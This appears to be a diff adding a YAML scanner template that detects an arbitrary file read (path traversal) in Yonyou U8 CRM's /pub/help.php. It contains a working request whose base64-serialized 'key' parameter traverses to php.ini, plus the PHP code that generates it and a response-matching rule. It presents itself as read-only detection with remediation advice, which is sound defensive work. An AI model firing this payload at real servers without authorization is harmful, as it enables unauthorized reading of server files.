@@ -1,0 +1,86 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1944
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /pub/help.php?key=YTozOntpOjA7czoyNDoiLy4uLy4uLy4uL2FwYWNoZS9waHAuaW5pIjtpOjE7czoxOiIxIjtpOjI7czoxOiIyIjt9
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      编码内容
+      <?php
+      $arr = array(
+      "/../../../apache/php.ini",
+      "1",
+      "2"
+      );
+
+      $key = base64_encode(serialize($arr));
+
+      echo $key;
+
+      ?>
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      extension_dir
+      [PHP]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+  - php
+Tech:
+  - yonyou
+Tags:
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友crm客户关系管理help.php存在任意文件读取漏洞
+    Description: |-
+      路径穿越/文件读取读取特征文件（php.ini），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: body="用友 U8CRM"
+  en:
+    Name: Yonyou Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (php.ini); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: Yonyou
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
